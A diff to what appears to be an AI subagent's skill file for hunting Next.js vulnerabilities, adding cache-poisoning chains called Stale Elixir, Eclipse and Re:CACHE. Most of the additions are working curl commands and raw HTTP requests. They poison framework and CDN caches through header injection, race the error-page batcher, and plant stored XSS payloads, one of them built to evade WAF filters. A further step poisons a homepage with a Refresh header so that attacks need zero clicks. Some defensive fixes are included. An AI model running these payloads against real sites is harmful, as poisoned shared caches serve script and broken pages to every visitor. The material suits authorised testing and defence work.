@@ -1,5 +1,5 @@
 ---
-description: Hunt Next.js specific vulnerabilities — Server Actions arbitrary function execution, Middleware auth bypass via static asset paths, ISR cache poisoning, Image Optimization SSRF (/_next/image), RSC payload leakage, getServerSideProps injection, source map exposure, debug endpoint leakage. Use when target runs Next.js 13/14/15 or any React SSR framework.
+description: Hunt Next.js specific vulnerabilities — Server Actions arbitrary function execution, Middleware auth bypass via static asset paths, ISR cache poisoning incl. x-now-route-matches/__nextDataReq stale-elixir CP->SXSS chain (CVE-2024-46982) and Eclipse race-condition fix-bypass (CVE-2025-32421: batcher cacheKey /_error-0 race returns pageProps as text/html on patched 14.2.10-15.1.5; needs enriched _error pageProps via getInitialProps + external CDN Fastly/Cloudflare override), Re:CACHE Rsc content-type confusion -> 0-click SXSS, Image Optimization SSRF (/_next/image), RSC payload leakage, getServerSideProps injection, source map exposure, debug endpoint leakage. Use when target runs Next.js 13/14/15 or any React SSR framework.
 mode: subagent
 permission:
   read: allow
@@ -141,8 +141,11 @@ Next.js is the de-facto default React full-stack framework, and its "magic" requ
 - **Middleware auth bypass** — one unauthenticated header (`x-middleware-subrequest`) skips the entire middleware layer, defeating auth/CSP/cache-control for any app that does auth in `middleware.ts` (CVE-2025-29927, 9.1; exploited in the wild within days; ~4 years of versions affected). Recurring family: CVE-2025-30218, CVE-2025-57822, CVE-2024-51479, CVE-2026-44573/74/75, CVE-2026-64642.
 - **Server Actions are public HTTP endpoints** — `'use server'` functions compile to POST endpoints reached by a client-supplied action ID (`Next-Action` header) with **no framework auth**. IDs are encrypted but extractable from public JS chunks (CVE-2026-64643) → unauth RPC, IDOR on args, SSRF via Host/forwarding (CVE-2024-34351, CVE-2026-64649), CSRF Origin bypass (CVE-2026-27978), DoS (CVE-2024-56332, CVE-2026-44579, CVE-2026-64641/46).
 - **Image Optimization `/_next/image` SSRF** — a server-side proxy for arbitrary URLs. Redirect-chain hops and DNS-rebinding TOCTOU bypass `remotePatterns` allowlists; `dangerouslyAllowSVG`/`BYPASS_TYPES` turn it into exfil/XSS; `**` wildcard = blind SSRF (CVE-2022-39239, CVE-2025-6087 9.1, CVE-2026-3125, CVE-2026-44577, CVE-2025-59471, CVE-2026-27980, CVE-2026-64644).
-- **Cache poisoning** — ISR/SSR full-route-cache and CDN `s-maxage` poisoning (CVE-2024-46982, CVE-2025-49826, CVE-2025-49005), RSC cache-variant/cache-busting collisions (CVE-2026-44576, CVE-2026-44582), cross-user fetch-body cache leaks (CVE-2026-64647/48). Upstream CDNs amplify to persistent, user-facing attacks.
-- **RSC / data-route leakage** — `/_next/data/<buildId>/<page>.json` (Pages Router `getServerSideProps` JSON) and `?_rsc=` payloads served as separate content types that middleware frequently fails to protect (CVE-2025-32421, CVE-2026-44572/73/75).
+- **Cache poisoning** — ISR/SSR full-route-cache and CDN `s-maxage` poisoning (CVE-2025-49826, CVE-2025-49005), RSC cache-variant/cache-busting collisions (CVE-2026-44576, CVE-2026-44582), cross-user fetch-body cache leaks (CVE-2026-64647/48). Upstream CDNs amplify to persistent, user-facing attacks.
+- **Stale Elixir chain (CVE-2024-46982, zhero, PortSwigger WHOT-2025 #7)** — the `x-now-route-matches` header alone flips an SSR request to "SSG" → framework **internal** cache changes `Cache-Control` from `private, no-cache, no-store` to `s-maxage=1, stale-while-revalidate`; pair with the `__nextDataReq` URL param (data request returning `pageProps` JSON) to cache JSON at the page endpoint (DoS) — and the poisoned body is served as **`text/html`**, so any reflected `getServerSideProps` value (UA, cookie, locale, CSRF, theme, Host) becomes **stored XSS**. `__nextDataReq` was NOT covered by the fix; `/_next/data/{buildId}/page.json` is the twin trigger. Six-figure bounties; High→Critical. **No external CDN required** — internal framework cache only.
+- **Re:CACHE chain (unreported, zhero & inzo, June 2026; five-figure bounty)** — App Router `Rsc: 1` request returns the RSC payload as `text/x-component`; URL params are reflected raw after the `__PAGE__` marker (`<`/`>` unescaped because the context is deemed "safe"). If the app **mirrors request headers into response headers**, sending `Content-Type: text/html` overwrites the default (Next sets Content-Type only *if absent* — `server/send-payload.ts`), serving the payload as HTML → XSS. An external cache stores the variant; URL params are in the cache key, so the payload URL *is* the cache key (stored-XSS-in-URL). **0-click stage 2:** poison the homepage with `Refresh: 0; https://site/path?pwn=…` — every browser honors `Refresh` on `200` (unlike `Location`, 3xx-only, and without changing the cached status code); victim visits `/` → auto-refreshes onto the poisoned path. Works on **latest Next.js**; CVE-2025-57822 (`Location` processed by middleware only when request headers are reflected → full-read SSRF, <14.2.32/<15.4.7) was an optional extra — the chain deliberately works without it. Vercel position: no feasible framework fix since CDNs inconsistently honor `Vary: Rsc`.
+- **Eclipse race-condition fix-bypass (CVE-2025-32421, zhero, May 2025; GHSA-qpjv-v59x-3qc4)** — sequel to Stale Elixir: on versions 14.2.10–15.1.5 (after `x-now-route-matches` no longer altered Cache-Control but before the header was stripped at 15.1.6), a **batcher** (`lib/batcher.ts`, promise anti-duplication keyed on path+`-0`/`-1`, URL params excluded) lets two concurrent requests race on the shared `/_error-0` cacheKey. Request A (`x-now-route-matches` + `__nextDataReq`) triggers fn 3×; second error overwrites body to InternalServerError *after* pageProps HTML is generated. Request B (`x-now-route-matches` only) triggers fn once, no overwrite. If A reaches the batcher first, B receives the pageProps HTML as `text/html` → SXSS if `_error`/`_app` uses `getInitialProps` to hydrate user prefs (theme cookie, Sentry context — common on large platforms). Race works across *different* SSR paths (any that throw → `/_error-0`). **Conditioned exploitability**: needs enriched error pageProps + an external CDN that overrides origin Cache-Control (Fastly observed consistently; 200 with no freshness indicators → Fastly 2min TTL / Cloudflare default edge TTL). Bonus never-say-never path: SSG HTML written to `.next/server/pages`; after restart, `revalidate` is `undefined` (not 0) → `cacheEntry.revalidate < 1` check bypassed → 200 with no Cache-Control at all. Use Burp single-packet attack / parallel-tab group to neutralize jitter. Affected: <14.2.24, >15.0.0 <15.1.6; patched ≥14.2.24 and ≥15.1.6. Reported several BBP assets as High.
+- **RSC / data-route leakage** — `/_next/data/<buildId>/<page>.json` (Pages Router `getServerSideProps` JSON) and `?_rsc=` payloads served as separate content types that middleware frequently fails to protect (CVE-2026-44572/73/75).
 - **Source maps & debug exposure** — `.js.map` under `/_next/static/` leaks full source (recon for every other bug); dev WebSocket endpoints leak source / allow CSWSH (CVE-2025-48068, CVE-2026-27977).
 
 **When this skill is highest-yield:** self-hosted Next.js (`next start`, standalone, Docker) — most DoS/cache classes are NOT applicable on Vercel's managed platform. Middleware-auth, data-route, source-map, and Server-Action classes apply everywhere.
@@ -160,6 +163,14 @@ middleware-manifest.json in /_next/static  -> middleware used (auth bypass surfa
 images.remotePatterns / images.domains configured -> /_next/image SSRF surface
 'use server' / "Next-Action" strings in JS chunks -> Server Action surface
 revalidate: N / generateStaticParams -> ISR/SSR cache poisoning surface
+x-now-route-matches request header / ?__nextDataReq=1 -> stale-elixir CP chain (pages-router SSR, CVE-2024-46982)
+x-now-route-matches on versions 14.2.10-15.1.5 -> Eclipse surface (header no longer flips Cache-Control; still causes /_error-0 race, CVE-2025-32421)
+_error.tsx / _app.tsx with getInitialProps enriching pageProps (theme cookie, Sentry, user prefs) -> Eclipse SXSS amplifier
+External CDN (Fastly) present + origin Cache-Control overridden for non-JSON -> Eclipse external-cache chain
+.next/server/pages/ writable + process restart possible -> Eclipse never-say-never disk path
+Rsc: 1 request header + app reflecting request headers into response headers -> Re:CACHE content-type confusion (App Router)
+x-nextjs-prerender response header -> build-time static RSC (params NOT reflected; dynamic pages only are vulnerable)
+__NEXT_DATA__ script tag -> buildId for /_next/data/<buildId>/<page>.json poisoning twin
 productionBrowserSourceMaps: true or .map files returned -> source leak
 Custom 404/500 _error pages -> XSS surface (CVE-2018-18282, Next.js <=7.0.1)
 NODE_ENV!=production stack traces -> debug disclosure
@@ -171,6 +182,14 @@ NODE_ENV!=production stack traces -> debug disclosure
 - `curl <chunk>.js` then `.map` returns JSON with `sourcesContent` → source leak
 - `/_next/data/<buildId>/<page>.json` 200s unauthenticated → data-route leak
 - `Cache-Control: s-maxage=1, stale-while-revalidate` on a non-dynamic SSR route → cache poisoning
+- `?__nextDataReq=1` returns `pageProps` JSON on an SSR page → stale-elixir data-request surface (param is unfixed)
+- Same URL + `x-now-route-matches: 1` flips cache-control to `s-maxage=1` → SSG-confusion confirmed
+- `Rsc: 1` returns `content-type: text/x-component` payload with URL param reflected after `__PAGE__` (raw `<`/`>`) → Re:CACHE reflection surface
+- Request `Content-Type: text/html` echoed back in the response → header mirroring confirmed; Next did not overwrite it → override primitive
+- Response includes request headers (any) → CVE-2025-57822 `Location`-processing predicate satisfied → SSRF variant also live
+- x-now-route-matches on SSR page returns 500 HTML with Cache-Control unchanged (not s-maxage=1) → Eclipse-era version (14.2.10-15.1.5)
+- Two concurrent requests (header+__nextDataReq vs header-only) → one returns pageProps-as-HTML instead of InternalServerError → Eclipse race win
+- Clean GET after restart serves 200 with NO Cache-Control on a previously SSG-classified page → revalidate-undefined bypass (never-say-never)
 
 ---
 
@@ -224,6 +243,36 @@ curl -s "https://target/_next/image?url=https%3A%2F%2Fallowed.example.com%2Fredi
 ```bash
 # SSR pages-router non-dynamic route: watch for s-maxage=1, stale-while-revalidate (CVE-2024-46982)
 curl -s -D- https://target/dashboard | grep -iE "x-nextjs-cache|cache-control"
+# --- Stale Elixir chain (zhero, GHSA-gp8f-8m3g-qvj9) — framework INTERNAL cache, no CDN needed ---
+# 1) data-request probe (UNFIXED): SSR page returns pageProps JSON
+curl -s "https://target/dashboard?__nextDataReq=1" | head -c 200
+# 2) SSG confusion: header alone flips Cache-Control to s-maxage=1, stale-while-revalidate
+curl -s -D- -o /dev/null https://target/dashboard -H "x-now-route-matches: 1" | grep -i cache-control
+# 3) poison (NO cache-buster possible; use an unimportant endpoint only — see Disclaimer):
+curl -s "https://target/poc?__nextDataReq=1" -H "x-now-route-matches: 1" -H "User-Agent: <img src=x onerror=alert(1)>"
+#    clean GET /poc -> JSON DoS, or text/html + reflected UA -> STORED XSS (text/html content-type!)
+# 4) fix-bypass twin: poison via the data route instead of the param (buildId from __NEXT_DATA__)
+curl -s "https://target/_next/data/<buildId>/poc.json" -H "x-now-route-matches: 1"
+# 5) safe test: if Accept-Encoding is in the cache key, OMIT it on the poison request —
+#    browsers always send it, so real users stay on a separate cache variant (zhero BB technique)
+# 6) cache deception via stale-while-revalidate: revalidation window serves victim response to cache
+# --- Eclipse race-condition fix-bypass (CVE-2025-32421, zhero) — versions 14.2.10-15.1.5 ---
+# Preflight: pages router, SSR endpoint, version in (14.2.10, 14.2.23] or (15.0.0, 15.1.5];
+#   _error/_app uses getInitialProps to put request-influenced data into pageProps (theme cookie etc.);
+#   external CDN (Fastly/Cloudflare) present that may override Cache-Control for non-JSON.
+# 1) version probe: x-now-route-matches alone -> 500 HTML, Cache-Control UNCHANGED (not s-maxage=1)
+curl -s -D- -o /dev/null https://target/poc -H "x-now-route-matches: 1" | grep -iE "HTTP/|cache-control"
+# 2) race: send BOTH simultaneously (Burp single-packet / parallel tabs):
+#    Req A: x-now-route-matches + __nextDataReq  (fn x3, body rewritten to InternalServerError AFTER pageProps HTML)
+#    Req B: x-now-route-matches only             (fn x1, no overwrite; shares /_error-0 cacheKey)
+#    Win condition: B's response is pageProps HTML (text/html) instead of InternalServerError
+# 3) multi-path: A and B can hit DIFFERENT SSR paths — any that throw share /_error-0
+# 4) escalation: if _error pageProps contain theme cookie / UA / any reflected value -> SXSS;
+#    then race-poison a Fastly/Cloudflare cache that overrides origin Cache-Control for non-JSON
+# 5) never-say-never (low priority): write SSG HTML to .next/server/pages via header request,
+#    wait for restart (or find crash), revalidate becomes undefined -> clean GET returns 200,
+#    no Cache-Control -> Fastly 2min / Cloudflare default edge TTL caches the poisoned page
+# 6) tooling: James Kettle single-packet attack / Burp parallel request group to neutralize jitter
 # ISR revalidation race -> cached HTTP 204 (CVE-2025-49826)
 # GET page with RSC headers -> RSC payload instead of HTML (CVE-2025-49005)
 # Vary ?_rsc=<cache-busting value>, check shared-cache poisoning (CVE-2026-44576/82)
@@ -234,7 +283,18 @@ curl -s -D- https://target/dashboard | grep -iE "x-nextjs-cache|cache-control"
 ```bash
 # /_next/data/<buildId>/<protected>.json unauthenticated + ?locale= variants (CVE-2026-44573)
 # Page with ?_rsc=<value> / Next-Router-State-Tree headers; compare RSC vs HTML (CVE-2025-49005)
-# Race Pages-Router route, observe pageProps leak in responses (CVE-2025-32421)
+
+# --- Re:CACHE (App Router) — content-type confusion probe ---
+# 1) header-mirroring check: does ANY request header appear in the response?
+curl -s -D- -o /dev/null https://target/dashboard -H "X-ReCache-Probe: zz1" | grep -i "zz1"
+# 2) RSC payload + param reflection (dynamic page only; expect text/x-component)
+curl -s -D- https://target/dashboard?test=<b>rc1</b> -H "Rsc: 1" | head -c 400   # look: __PAGE__ marker, raw <b>
+# 3) content-type override (VARIANT 1 poison — also works WITHOUT a cache: reflected XSS in Rsc body)
+curl -s -D- "https://target/dashboard?test=<img+src=x+onerror=alert(1)>" -H "Rsc: 1" -H "Content-Type: text/html"
+# 4) static vs dynamic: x-nextjs-prerender present => served from disk, params NOT reflected -> skip
+# 5) 0-click stage 2 poison (poison / FIRST, then clean-GET it from a second client):
+curl -s -D- -o /dev/null https://target/ -H "Refresh: 0; https://target/dashboard?test=<payload>"
+# 6) optional SSRF variant (CVE-2025-57822, needs reflected headers): Location processed by middleware
 ```
 
 ### Phase 7 — Source maps & debug endpoints
@@ -276,11 +336,91 @@ curl -s -X POST https://target/dashboard -H "Next-Action: <id>" -H "Content-Type
 # Every action ID in client bundles is an unauth RPC endpoint; test IDOR, Origin:null, Host SSRF.
 ```
 
+**Stale Elixir — framework-internal CP -> DoS / stored XSS (CVE-2024-46982, zhero):**
+```http
+GET /poc?__nextDataReq=1 HTTP/1.1
+Host: target
+User-Agent: <img src=x onerror=alert(1)>
+x-now-route-matches: 1
+```
+```bash
+# Chain mechanics:
+#   __nextDataReq            -> request classified as data request -> pageProps JSON
+#   x-now-route-matches: 1   -> request classified as SSG -> Cache-Control s-maxage=1, SWR
+#   internal framework cache -> stores the JSON/payload at the page endpoint
+#   clean GET /poc           -> serves cached body as text/html (SXSS if anything reflected)
+# Preflight: pages router, non-dynamic SSR route (pages/dashboard.tsx NOT pages/blog/[slug].tsx),
+#   page uses getServerSideProps/getStaticProps; app-router-only and Vercel-hosted = unaffected.
+# Advisory: GHSA-gp8f-8m3g-qvj9 (13.5.1-14.2.9, fixed 14.2.9). __nextDataReq half UNFIXED.
+# Reflected candidates for SXSS: user-agent, session/uid cookie, locale, CSRF header, theme, Host.
+# WARNING: no cache-buster (internal cache); test only on unimportant endpoints or with permission.
+```
+
+**Eclipse — batcher race bypass of Stale-Elixir fix (CVE-2025-32421, zhero, GHSA-qpjv-v59x-3qc4):**
+```http
+# Req A (fn x3, body rewritten AFTER pageProps HTML generated):
+GET /poc?__nextDataReq=1 HTTP/1.1
+Host: target
+x-now-route-matches: 1
+
+# Req B (fn x1, no body overwrite; shares cacheKey /_error-0 with A):
+GET /other-ssr HTTP/1.1
+Host: target
+x-now-route-matches: 1
+```
+```
+# Mechanics: Batcher (lib/batcher.ts) dedupes concurrent promises by cacheKey = path + "-0"|"-1".
+#   URL params are NOT part of the cacheKey. Both requests' error-path calls use cacheKey /_error-0.
+#   If A's calls hit the batcher first, B reuses A's promise result: the pageProps HTML that A
+#   later rewrote to "InternalServerError" in its own response — B has no overwrite, serves it.
+# Win signal: B returns 200/500 with pageProps object rendered as text/html (not InternalServerError).
+# Amplifiers: (1) _app.getInitialProps hydrates theme cookie / UA / prefs into _error pageProps
+#   -> any reflected value becomes SXSS; (2) Fastly overrides Cache-Control when response is not
+#   JSON (observed repeatedly) -> external cache stores the text/html pageProps body.
+# Never-say-never: header request writes SSG HTML to .next/server/pages; after restart revalidate
+#   is undefined (fails-open past cacheEntry.revalidate < 1) -> clean GET = 200, no Cache-Control
+#   -> Fastly 2min TTL / Cloudflare default edge cache.
+# Versions: <14.2.24, >15.0.0 <15.1.6; patched >=14.2.24 and >=15.1.6. Pages router only.
+# Tooling: Burp single-packet / parallel-tab group (James Kettle) to beat network jitter.
+# Preflight: non-dynamic SSR route; confirm version via x-now-route-matches -> 500 with UNCHANGED
+#   Cache-Control (post-46982-fix signature); probe _error pageProps for request-influenced data.
+```
+
+**Re:CACHE — two-stage poison → 0-click SXSS (App Router, unreported):**
+```http
+GET /targeted-path?pwn=<img+src=x+onerror=b='0)';a='javascript'%2b':'%2b'alert'%2b'(';frames['loca'%2b'tion']=a%2bb> HTTP/1.1
+Host: targeted-site.com
+Rsc: 1
+Content-Type: text/html
+
+GET / HTTP/1.1
+Host: targeted-site.com
+Refresh: 0; https://targeted-site.com/targeted-path?pwn=<img+src=x+onerror=b='0)';a='javascript'%2b':'%2b'alert'%2b'(';frames['loca'%2b'tion']=a%2bb>
+```
+```
+# Mechanics: request headers are mirrored into response headers by the app's proxy/middleware;
+#   Next.js sets response Content-Type ONLY if absent (server/send-payload.ts) -> our text/html sticks;
+#   Rsc: 1 flips the body to the React Server Component payload (text/x-component default, < > unescaped,
+#   URL params reflected after the __PAGE__ marker on DYNAMIC pages; static pages have x-nextjs-prerender);
+#   external cache stores the variant (params in cache key -> payload URL is the cache key itself).
+# Stage 2: Refresh header (works on 200, all browsers, cached status unchanged) auto-redirects every
+#   visitor of / to the poisoned URL -> ZERO user interaction. Location only works on 3xx - do not use.
+# Payload uses string-concat + frames['location'] to slip past naive WAFs (no literal javascript:).
+# Optional (CVE-2025-57822, <14.2.32/<15.4.7): reflected headers make middleware process Location -> full-read SSRF.
+# Static files (_next/static): headers NOT mirrored, Refresh ignored in script[src] -> chain fails there.
+# Preflight: App Router, dynamic route, header reflection, an external cache honoring the URL query.
+```
+
 **Detection responses:**
 ```
 # Confirmed middleware bypass:     protected route 200s with header, 307/403 without (replay twice)
 # Confirmed SSRF:                  OOB callback or fetched internal response via /_next/image
 # Confirmed cache poisoning:       poisoned response served to a second, clean client
+# Confirmed Re:CACHE:               ?pwn=... URL serves text/html (not text/x-component) + executing XSS;
+#                                   homepage 200 + Refresh header -> clean browser navigates to poisoned path
+# Confirmed Eclipse:                 Req B (header-only) returns pageProps HTML (text/html) while concurrent
+#                                   Req A (header+__nextDataReq) returns InternalServerError; reproduced x3;
+#                                   if _error pageProps contain a reflected value and CDN overrides CC -> SXSS chain
 # Confirmed Server Action issue:   exact action ID + request triggering a server-side side-effect/data return
 # Confirmed source leak:           .map file returns sourcesContent (full source reconstruction)
 ```
@@ -296,9 +436,11 @@ curl -s -X POST https://target/dashboard -H "Next-Action: <id>" -H "Content-Type
    **Burp wiring:** Probe Next.js-specific surfaces (`/_next/data/`, `/api/`, `/_next/static/` traversal, middleware bypass paths) via `burp_send_http1_request(content, targetHostname, targetPort, usesHttps)` — inspect for ISR cache poisoning, image-optimizer SSRF (`/_next/image?url=`), or middleware auth bypass.
 2. **Server Actions assume client-trust** — `'use server'` functions become public POST endpoints with no framework auth; IDs are hidden-by-encryption, not access-controlled, and leak via client bundles (CVE-2026-64643). Validate/authenticate/authorize inside every action; rate-limit; rotate the encryption key.
 3. **Server-side fetchers follow redirects / trust DNS once** — `/_next/image`, `rewrites()`, and `fetch` in middleware/actions re-use DNS results without re-validating allowlists (CVE-2025-6087, CVE-2026-3125, CVE-2026-64645, CVE-2026-64649). Use `redirect: 'manual'`, pin DNS/IP, egress-allowlist.
-4. **Caching without variant partitioning** — ISR/full-route, RSC, and CDN `s-maxage` caches key on insufficient input so user-specific or transient responses get stored (CVE-2024-46982, CVE-2025-49005/49826, CVE-2026-44576/82, CVE-2026-64647/48). Never cache user-specific pages; key on Vary; disable `stale-while-revalidate` on sensitive routes.
+4. **Caching without variant partitioning** — ISR/full-route, RSC, and CDN `s-maxage` caches key on insufficient input so user-specific or transient responses get stored (CVE-2025-49005/49826, CVE-2026-44576/82, CVE-2026-64647/48). Never cache user-specific pages; key on Vary; disable `stale-while-revalidate` on sensitive routes. **Stale-elixir sub-case (CVE-2024-46982):** the framework itself classifies a request as SSG from the mere presence of `x-now-route-matches` (and as a data request from `__nextDataReq`), then caches SSR output with `s-maxage=1, stale-while-revalidate` in the *internal* cache — strip/reject `x-now-route-matches` at the edge, never rely on the framework cache for user-specific pages, and treat `__nextDataReq` as attacker-controlled (unfixed).
 5. **Dev/debug artifacts shipped or reachable** — `productionBrowserSourceMaps: true`, `.map` files, dev endpoints, un-restricted HMR WebSockets (CVE-2025-48068, CVE-2026-27977). Maps off in prod, block `.map` at the edge, bind dev server to localhost.
 6. **Unbounded resource consumption on request-triggered work** — image optimization buffers whole files in memory (CVE-2025-59471, CVE-2026-44577), unbounded disk cache (CVE-2026-27980), hanging/oversized Server Actions (CVE-2024-56332, CVE-2026-44579, CVE-2026-64641/46). Size limits, LRU, timeouts, rate limits.
+7. **Request headers mirrored into response headers** — app-level proxy/middleware copies inbound headers verbatim to the response; Next.js then only sets `Content-Type` if absent (`server/send-payload.ts:73`), so the attacker's `text/html` wins over `text/x-component`. Never reflect request headers into responses (deny-list `Content-Type`, `Location`, `Refresh`, `Set-Cookie` at minimum); pair with a cache that honors `Vary: Rsc` — CDNs frequently do not, which Vercel considers unfixable framework-side.
+8. **Batcher promise anti-duplication + late body rewrite (Eclipse, CVE-2025-32421)** — `lib/batcher.ts` dedupes concurrent `fn` promises by `cacheKey = path + "-0"|" -1"` (URL params excluded). Concurrent error-path calls from different requests share `/_error-0`; the request that triggers the body rewrite (InternalServerError) has already generated pageProps HTML that a sibling request can serve unrewritten. Partial fix for CVE-2024-46982 (Cache-Control no longer altered at 14.2.10) left this race open until 14.2.24/15.1.6. `revalidate` is `undefined` (fails open past `< 1`) after restart on disk-cached SSG output. Fix: include method/param/state in cacheKey; reject `x-now-route-matches` from clients entirely; treat `undefined` revalidate as invalid.
 
 ---
 
@@ -309,6 +451,9 @@ curl -s -X POST https://target/dashboard -H "Next-Action: <id>" -H "Content-Type
 - **Image optimizer allowlist bypass:** redirect-chain hop through an allowed domain (never re-validated); DNS-rebinding TOCTOU; `dangerouslyAllowSVG`/XML content-sniffing; `BYPASS_TYPES` (BMP) passthrough to exfil arbitrary bytes; `**` wildcard `remotePatterns`.
 - **CDN/`s-maxage` amplification:** any crafted response with `Cache-Control: s-maxage=1, stale-while-revalidate` is cached by upstream CDNs → persistent poisoning (CVE-2024-46982, CVE-2025-49826).
 - **Cache-busting collision:** force `_rsc` cache-busting value collisions in shared caches to poison RSC responses (CVE-2026-44582).
+- **Stale-elixir fix bypasses:** `__nextDataReq` was not covered by GHSA-gp8f-8m3g-qvj9 (still live); the `/_next/data/{buildId}/page.json` route + `x-now-route-matches` is the twin that poisons the same page endpoint; `stale-while-revalidate` enables cache-deception (revalidate with a victim response → cache their personal data). Safe testing: when `Accept-Encoding` is in the cache key, omit it on the poison request so browser users (who always send it) remain on a separate variant.
+- **Eclipse (CVE-2025-32421) — race the batcher on 14.2.10–15.1.5:** header no longer flips Cache-Control (fix landed) but still drives `/_error-0` calls; concurrent `__nextDataReq` + header-only pair wins when A reaches the batcher first. Different SSR paths share the cacheKey. Amplify via `_app.getInitialProps` (theme cookie / prefs in `_error` pageProps) and Fastly CDN that overrides origin Cache-Control for non-JSON bodies. Never-say-never: disk-cached SSG HTML + process restart → `revalidate` undefined fails open → 200 with no Cache-Control → Fastly 2min / Cloudflare default edge TTL. Neutralize jitter with Kettle single-packet / Burp parallel group. Patched ≥14.2.24 / ≥15.1.6 (GHSA-qpjv-v59x-3qc4); pre-patch strip `x-now-route-matches` at the edge and never put request-influenced data in `_error` pageProps.
+- **Re:CACHE 0-click:** `Refresh: 0; <poisoned-url>` replaces `Location` (3xx-only) on cached 200s — all browsers, cached status unchanged; two-stage chain (poison payload URL, then poison `/`). CVE-2025-57822 `Location`-SSRF path is optional — chain holds on fully patched Next.js. WAF evasion: `javascript`/`:` built via `%2b` concat + `frames['loca'%2b'tion']` assignment instead of `window.location`; static `_next/static` assets break the chain (headers not mirrored, `Refresh` ignored in `script[src]`).
 - **Origin/CSRF bypass:** `Origin: null` from sandboxed/opaque contexts treated as "missing" (CVE-2026-27978); crafted `Host` + `X-Forwarded-Host` to make Server Action requests appear first-party (CVE-2024-34351).
 - **Request-boundary confusion:** `Transfer-Encoding: chunked` on `DELETE`/`OPTIONS` to rewritten proxied routes (CVE-2026-29057); single crafted request parsed as two → response queue poisoning (CVE-2024-34350).
 
@@ -321,7 +466,7 @@ Before reporting, demonstrate ONE of these with a full request→response pair, 
 1. **Middleware auth bypass** — protected route flips 403/307 → 200 when `x-middleware-subrequest` is added (with and without header shown).
 2. **Server Action privilege/IDOR/data access** — an unauthenticated action invocation returns another user's data or performs an unauthorized side-effect (exact action ID captured).
 3. **SSRF** — OOB callback or fetched internal response through `/_next/image` (or `rewrites()`/action forwarding).
-4. **Cache poisoning** — poisoned response served to a second, clean client.
+4. **Cache poisoning** — poisoned response served to a second, clean client. Stale-elixir: clean `GET /page` (no param, no header) must serve the cached `pageProps` JSON (DoS) or, with a reflected value in `text/html`, the XSS payload — show the `Content-Type` flip and the clean-client fetch; framework-internal cache only is sufficient (no CDN required). Re:CACHE: poisoned `?pwn=` URL must return `Content-Type: text/html` (not `text/x-component`) with the executing payload to a second client, and the homepage `Refresh` header must navigate a clean browser there without any click on the payload URL. Eclipse (CVE-2025-32421): show Req A (header+`__nextDataReq`) and Req B (header-only) sent concurrently; Req B must return pageProps-as-`text/html` (not InternalServerError) ×3; if claiming SXSS, the pageProps must contain a request-influenced value and the CDN must cache the non-JSON body (show second-client fetch). Single 200 on one side of the race alone is not sufficient — the *difference* under concurrency is the oracle.
 5. **Source/data-route leak** — `.map` `sourcesContent` extraction, or `/_next/data/…` returning `pageProps` that the HTML page did not render.
 6. **CSWSH / dev exposure** — WebSocket `Origin` gap proven (source exfil or state change from a malicious page).
 
@@ -349,6 +494,12 @@ All items are verified framework CVEs/advisories (see Disclosed Report Citations
 
 **Scenario E — Locale-less data route bypasses middleware auth (CVE-2026-44573, 7.5).** `/_next/data/<buildId>/…` without a locale prefix returns SSR `pageProps` JSON unauthenticated. Lesson: auth in middleware does not cover every transport; enumerate `.rsc`, locale-less, and segment-prefetch variants.
 
+**Scenario F — Stale Elixir: internal-cache poisoning → stored XSS (CVE-2024-46982, GHSA-gp8f-8m3g-qvj9, zhero; PortSwigger top-10 2025 #7).** On pages-router SSR routes (13.5.1–14.2.9, not Vercel), the `x-now-route-matches` header alone reclassifies an SSR request as SSG, flipping `Cache-Control` to `s-maxage=1, stale-while-revalidate` in the framework's *internal* cache; `?__nextDataReq=1` forces the `pageProps` JSON shape. Poisoning once stores that JSON at the page endpoint (DoS for every visitor) — and because the clean URL is served as `text/html`, any `getServerSideProps`-reflected value (user-agent, cookie, locale, CSRF, theme) turns the poison into **stored XSS** with no further interaction. `__nextDataReq` remains unfixed; `/_next/data/{buildId}/` is the twin trigger; `stale-while-revalidate` also yields cache-deception against victim responses. Reported across money-transfer, crypto, e-commerce: High–Critical, cumulative six-figure bounties. Lesson: never trust framework request-classification headers; test cache-poison chains on internal caches, not just CDNs — and only on unimportant endpoints (no cache-buster exists).
+
+**Scenario H — Eclipse: batcher race bypasses Stale-Elixir fix → SXSS via external CDN (CVE-2025-32421, GHSA-qpjv-v59x-3qc4, zhero, May).** On 14.2.10–15.1.5 (after Cache-Control no longer flipped, before header strip), zhero found the `x-now-route-matches` header still drove `fn` to fire with cacheKey `/_error-0`; pairing with `__nextDataReq` caused a second error whose body rewrite happened *after* pageProps HTML was generated. Racing a header-only request against a header+`__nextDataReq` request on the shared batcher key made the header-only response serve the pageProps HTML unrewritten. Amplifiers: (1) `_app.getInitialProps` hydrating a theme cookie / prefs into `_error` pageProps on a very large platform; (2) Fastly consistently overriding origin Cache-Control when the body was not JSON → external cache stored the text/html pageProps as SXSS. Bonus never-say-never: disk-cached SSG HTML + server restart → `revalidate` undefined passes the `< 1` check → 200 with no Cache-Control → Fastly 2min / Cloudflare default edge TTL. Several BBP assets reported as High. Lessons: (1) a fix that only changes Cache-Control leaves the race open; (2) always re-test the *previous* CVE's trigger on the patched version for *behavioral* differences (500 + unchanged CC vs s-maxage); (3) batcher cacheKeys that omit params/method invite cross-request promise reuse; (4) `_error` pageProps are an attack surface; (5) use single-packet / parallel groups to beat jitter.
+
+**Scenario G — Re:CACHE: mirrored headers + Rsc payload → 0-click SXSS on latest Next.js (unreported, zhero & inzo, June 2026; five-figure bounty).** A globally critical-services company reflected request headers into response headers. Adding `Rsc: 1` returned the App Router React Server Component payload (`text/x-component`) with URL params reflected raw after `__PAGE__`; overriding via mirrored `Content-Type: text/html` switched context to HTML (Next sets Content-Type only when absent). Cloudflare cached the variant — params in cache key, so the payload URL was the cache key (stored XSS reachable by URL). Interaction removed with a *second* poison: homepage `Refresh: 0; https://site/path?pwn=…` auto-forwards every visitor; `Refresh` chosen because `Location` only applies on 3xx and would change the cached status. CVE-2025-57822 SSRF (middleware `Location` processing when headers reflected) was available but deliberately excluded so the chain survives patching. Never reported to Vercel — depends on app-level header reflection plus external cache ignoring `Vary: Rsc`, which Vercel says is unfixable framework-side. Close sibling of Stale Elixir (Scenario F): same content-type-confusion family, "safe type" breakout (`pageProps` vs RSC payload). Lessons: (1) mirror-probe every header on an App Router dynamic route with `Rsc: 1`; (2) test `Refresh` as a 200-status redirector for cache chains; (3) cache-key params turn reflected XSS into SXSS.
+
 ---
 
 ## Disclosed Report Citations
@@ -358,7 +509,7 @@ Distilled from **55 verified CVEs (NVD 2.0 API)** and **15 verified GHSAs (OSV A
 **Framework CVEs (middleware/auth bypass — 8):**
 - **CVE-2025-29927** — middleware auth bypass via `x-middleware-subrequest` — **9.1**.
